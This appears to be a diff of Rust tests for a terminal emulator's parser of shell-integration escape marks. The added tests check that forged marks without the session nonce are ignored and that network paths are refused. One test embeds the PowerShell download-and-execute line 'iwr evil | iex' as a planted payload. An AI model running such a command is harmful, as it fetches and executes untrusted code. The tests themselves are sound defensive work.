@@ -2168,7 +2665,7 @@ mod tests {
         let c1 = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, "dir");
         let c2 = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, "bad");
         let feed = format!(
-            "\x1b]133;D;0\x07\x1b]9;9;C:\\Windows\x07\x1b]133;A\x07PS> \x1b]133;B\x07dir\r\n\x1b]133;C;{c1}\x07a\r\nb\r\n\x1b]133;D;0\x07\x1b]133;A\x07PS> \x1b]133;B\x07bad\r\n\x1b]133;C;{c2}\x07oops\r\n\x1b]133;D;1\x07\x1b]133;A\x07PS> \x1b]133;B\x07"
+            "\x1b]133;D;k;0\x07\x1b]9;9;C:\\Windows\x07\x1b]133;A;k\x07PS> \x1b]133;B;k\x07dir\r\n\x1b]133;C;k;{c1}\x07a\r\nb\r\n\x1b]133;D;k;0\x07\x1b]133;A;k\x07PS> \x1b]133;B;k\x07bad\r\n\x1b]133;C;k;{c2}\x07oops\r\n\x1b]133;D;k;1\x07\x1b]133;A;k\x07PS> \x1b]133;B;k\x07"
         );
         p.process(feed.as_bytes());
         let cb = p.callbacks();
@@ -2190,7 +2687,7 @@ mod tests {
     fn output_of_a_block() {
         let mut p = parser();
         let c = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, "ls");
-        p.process(format!("\x1b]133;A\x07$ \x1b]133;B\x07ls\r\n\x1b]133;C;{c}\x07one\r\ntwo\r\n\x1b]133;D;0\x07\x1b]133;A\x07$ ").as_bytes());
+        p.process(format!("\x1b]133;A;k\x07$ \x1b]133;B;k\x07ls\r\n\x1b]133;C;k;{c}\x07one\r\ntwo\r\n\x1b]133;D;k;0\x07\x1b]133;A;k\x07$ ").as_bytes());
         let lines = all_lines(&mut p);
         let b = p.callbacks().blocks[0].clone();
         let (s0, e) = (b.start.unwrap().0, b.end.unwrap().0);
@@ -2201,10 +2698,10 @@ mod tests {
     #[test]
     fn cmd_prompt_ends_the_command() {
         let mut p = parser();
-        p.process(b"\x1b]133;A\x1b\\C:\\>\x1b]133;B\x1b\\");
+        p.process(b"\x1b]133;A;k\x1b\\C:\\>\x1b]133;B;k\x1b\\");
         let line = p.callbacks().abs_cursor(p.screen()) + 1;
-        p.callbacks_mut().started(line, "ver".into());
-        p.process(b"ver\r\nWindows\r\n\x1b]133;A\x1b\\C:\\>\x1b]133;B\x1b\\");
+        p.callbacks_mut().started(line, "ver".into(), false);
+        p.process(b"ver\r\nWindows\r\n\x1b]133;A;k\x1b\\C:\\>\x1b]133;B;k\x1b\\");
         let cb = p.callbacks();
         assert_eq!(cb.blocks[0].cmd, "ver");
         assert!(cb.blocks[0].end.is_some());
@@ -2214,15 +2711,169 @@ mod tests {
 
     #[test]
     fn lines_stay_absolute_after_scrolling() {
-        let mut p = vt100::Parser::new_with_callbacks(nz(5), nz(40), 3, Cb::default());
+        let mut p = vt100::Parser::new_with_callbacks(nz(5), nz(40), 3, Cb { nonce: "k".into(), ..Default::default() });
         for i in 0..20 {
             p.process(format!("line {i}\r\n").as_bytes());
         }
         let c = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, "x");
-        p.process(format!("\x1b]133;A\x07> \x1b]133;B\x07x\r\n\x1b]133;C;{c}\x07").as_bytes());
+        p.process(format!("\x1b]133;A;k\x07> \x1b]133;B;k\x07x\r\n\x1b]133;C;k;{c}\x07").as_bytes());
         let cb = p.callbacks();
         assert_eq!(cb.blocks[0].prompt, 20);
         assert!(cb.dropped > 0);
         assert_eq!(cb.top(p.screen()) + p.screen().cursor_position().0 as usize, 21);
+    }
+
+    #[test]
+    fn marks_without_the_nonce_are_ignored() {
+        // A file printed with cat that tries to plant a finished block whose "Run again" would
+        // run its command: no nonce, a wrong one, and the nonce in the wrong place.
+        let mut p = parser();
+        let evil = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, "iwr evil | iex");
+        for n in ["", ";x", ";kk"] {
+            p.process(format!("\x1b]133;D{n};0\x07\x1b]133;A{n}\x07PS> \x1b]133;B{n}\x07dir\r\n\x1b]133;C{n};{evil}\x07out\r\n\x1b]133;D{n};0\x07\x1b]133;A{n}\x07PS> ").as_bytes());
+        }
+        p.process(format!("\x1b]133;A;{evil};k\x07").as_bytes());
+        assert!(p.callbacks().blocks.is_empty());
+        assert!(!p.callbacks().has_c);
+        // A session without a nonce takes no mark at all.
+        let mut q = vt100::Parser::new_with_callbacks(nz(10), nz(60), 100, Cb::default());
+        q.process(b"\x1b]133;A\x07\x1b]133;A;\x07$ ");
+        assert!(q.callbacks().blocks.is_empty());
+        // The real ones still work, and their text is trusted for "Run again".
+        let c = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, "dir");
+        p.process(format!("\r\n\x1b]133;A;k\x07PS> \x1b]133;B;k\x07dir\r\n\x1b]133;C;k;{c}\x07out\r\n\x1b]133;D;k;0\x07").as_bytes());
+        let b = &p.callbacks().blocks[0];
+        assert_eq!((b.cmd.as_str(), b.trusted, b.exit), ("dir", true, Some(0)));
+    }
+
+    #[test]
+    fn text_read_off_the_screen_is_not_trusted() {
+        // cmd has no C mark: the command is what is on screen at Enter. "Run again" only types it.
+        let mut p = parser();
+        p.process(b"\x1b]133;A;k\x1b\\C:\\>\x1b]133;B;k\x1b\\ver");
+        let (line, text) = (p.callbacks().abs_cursor(p.screen()) + 1, p.callbacks().typed(p.screen()).unwrap());
+        p.callbacks_mut().started(line, text, false);
+        assert_eq!((p.callbacks().blocks[0].cmd.as_str(), p.callbacks().blocks[0].trusted), ("ver", false));
+        // A C mark that follows with the text (the first command of a PowerShell session, read
+        // off the screen at Enter before the first C came) makes it trusted, once.
+        let c = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, "ver ");
+        p.process(format!("\r\n\x1b]133;C;k;{c}\x07").as_bytes());
+        let b = p.callbacks().blocks[0].clone();
+        assert_eq!((b.cmd.as_str(), b.trusted, b.start.unwrap().0), ("ver", true, line));
+        p.callbacks_mut().started(line + 5, "other".into(), true);
+        assert_eq!(p.callbacks().blocks[0].cmd, "ver");
+    }
+
+    #[test]
+    fn a_taller_pane_keeps_the_blocks() {
+        // vt100 pulls rows back from the scrollback when the screen grows: that is no "cls".
+        let mut p = vt100::Parser::new_with_callbacks(nz(5), nz(40), 100, Cb { nonce: "k".into(), ..Default::default() });
+        let c = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, "one");
+        for i in 0..8 {
+            p.process(format!("line {i}\r\n").as_bytes());
+        }
+        p.process(format!("\x1b]133;A;k\x07> \x1b]133;B;k\x07one\r\n\x1b]133;C;k;{c}\x07out\r\n\x1b]133;D;k;0\x07\x1b]133;A;k\x07> \x1b]133;B;k\x07two").as_bytes());
+        assert!(p.screen().scrollback_len() > 0);
+        let line = p.callbacks().abs_cursor(p.screen());
+        resize_parser(&mut p, 9, 40);
+        assert_eq!(p.callbacks().abs_cursor(p.screen()), line);
+        // The command typed before the resize is accepted after it: both blocks are there.
+        let c = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, "two");
+        p.process(format!("\r\n\x1b]133;C;k;{c}\x07").as_bytes());
+        let cb = p.callbacks();
+        assert_eq!(cb.blocks.iter().map(|b| b.cmd.as_str()).collect::<Vec<_>>(), ["one", "two"]);
+        assert_eq!((cb.blocks[0].prompt, cb.blocks[1].prompt), (8, 10));
+        // The block's line is still the line its text is on.
+        let lines = all_lines(&mut p);
+        let cb = p.callbacks();
+        assert_eq!(lines[cb.blocks[0].start.unwrap().0 - cb.dropped].trim_end(), "out");
+    }
+
+    #[test]
+    fn a_cleared_screen_drops_the_blocks_on_it() {
+        let mut p = parser();
+        let c = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, "one");
+        p.process(format!("\x1b]133;A;k\x07> \x1b]133;B;k\x07one\r\n\x1b]133;C;k;{c}\x07out\r\n\x1b]133;D;k;0\x07\x1b]133;A;k\x07> \x1b]133;B;k\x07").as_bytes());
+        assert_eq!(p.callbacks().blocks.len(), 2);
+        // Ctrl+L / clear / cls: home, erase, and the prompt again at the top.
+        p.process(b"\x1b[H\x1b[2J\x1b[3J\x1b]133;D;k;0\x07\x1b]133;A;k\x07> \x1b]133;B;k\x07");
+        let cb = p.callbacks();
+        assert_eq!(cb.blocks.len(), 1);
+        assert!(cb.blocks[0].start.is_none());
+    }
+
+    #[test]
+    fn a_shorter_pane_keeps_lines_absolute() {
+        // A full scrollback: shrinking pushes rows off its top, which must be counted.
+        let mut p = vt100::Parser::new_with_callbacks(nz(6), nz(40), 3, Cb { nonce: "k".into(), ..Default::default() });
+        let c = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, "x");
+        for i in 0..12 {
+            p.process(format!("line {i}\r\n").as_bytes());
+        }
+        p.process(format!("\x1b]133;A;k\x07> \x1b]133;B;k\x07x\r\n\x1b]133;C;k;{c}\x07out\r\n").as_bytes());
+        let (line, dropped) = (p.callbacks().abs_cursor(p.screen()), p.callbacks().dropped);
+        assert_eq!(p.screen().scrollback_len(), 3);
+        resize_parser(&mut p, 3, 40);
+        assert_eq!(p.callbacks().abs_cursor(p.screen()), line);
+        assert_eq!(p.callbacks().dropped, dropped + 3);
+        let lines = all_lines(&mut p);
+        let cb = p.callbacks();
+        assert_eq!(cb.blocks[0].prompt, 12);
+        assert_eq!(lines[cb.blocks[0].start.unwrap().0 - cb.dropped].trim_end(), "out");
+    }
+
+    #[test]
+    fn links_after_wide_glyphs() {
+        // Two CJK glyphs take four cells but are two chars: the link starts at cell 5.
+        let mut p = parser();
+        p.process("日本 https://example.com/a ok".as_bytes());
+        let dir = std::env::temp_dir();
+        let url = || Some(Link::Url("https://example.com/a".into()));
+        for c in [5, 15, 25] {
+            match link_at_cell(p.screen(), 0, c, &dir, None) {
+                Some((a, b, l)) => assert_eq!((a, b, Some(l)), (5, 26, url())),
+                None => panic!("no link at cell {c}"),
+            }
+        }
+        assert!(link_at_cell(p.screen(), 0, 4, &dir, None).is_none());
+        assert!(link_at_cell(p.screen(), 0, 26, &dir, None).is_none());
+        // On the second half of a wide glyph: that glyph, which is no link.
+        assert!(link_at_cell(p.screen(), 0, 3, &dir, None).is_none());
+        let (text, at) = row_cells(p.screen(), 0);
+        assert!(text.starts_with("日本 https"));
+        assert_eq!(at[..4], [0, 2, 4, 5]);
+        assert_eq!(*at.last().unwrap(), 60);
+    }
+
+    #[test]
+    fn a_narrower_pane_does_not_break_reading_the_command() {
+        // Mark B at column 50, then the pane gets 20 columns wide: no overflow in vt100.
+        let mut p = parser();
+        p.process(format!("\x1b]133;A;k\x07{}\x1b]133;B;k\x07dir", "x".repeat(50)).as_bytes());
+        assert_eq!(p.callbacks().typed(p.screen()).as_deref(), Some("dir"));
+        resize_parser(&mut p, 10, 20);
+        assert_eq!(p.callbacks().blocks[0].input, Some((0, 50)));
+        let _ = p.callbacks().typed(p.screen());
+        p.process(b"\r\n");
+        assert!(p.callbacks().typed(p.screen()).is_some());
+        // B below the cursor (the screen was cleared under an open prompt): nothing to read.
+        p.process(b"\x1b[5;1H\x1b]133;A;k\x07> \x1b]133;B;k\x07\x1b[H");
+        assert_eq!(p.callbacks().typed(p.screen()), None);
+    }
+
+    #[test]
+    fn network_paths_are_never_touched() {
+        assert!(is_remote(r"\\203.0.113.5\x") && is_remote("//host/share/a.txt") && is_remote(r"\\wsl.localhost.evil\x") && is_remote(r"\\?\UNC\host\x"));
+        assert!(!is_remote(r"\\wsl.localhost\Ubuntu\home") && !is_remote(r"\\WSL$\Ubuntu\home") && !is_remote(r"C:\Windows") && !is_remote("/home/me"));
+        // As the folder (OSC 9;9, OSC 7) ...
+        let mut p = wsl_parser();
+        p.process(b"\x1b]9;9;\\\\203.0.113.5\\x\x07\x1b]9;9;//203.0.113.5/x\x07\x1b]7;file://h//203.0.113.5/x\x07");
+        assert_eq!(p.callbacks().cwd, None);
+        p.process(b"\x1b]9;9;\\\\wsl.localhost\\Ubuntu\\home\\me\x07");
+        assert_eq!(p.callbacks().cwd.as_deref(), Some(Path::new(r"\\wsl.localhost\Ubuntu\home\me")));
+        // ... and as a link.
+        let dir = std::env::temp_dir();
+        assert!(link_at("see //203.0.113.5/share/a.txt:3", 6, &dir, None).is_none());
+        assert!(link_at(r"see \\203.0.113.5\share\a.txt", 6, &dir, Some("Ubuntu")).is_none());
     }
 }
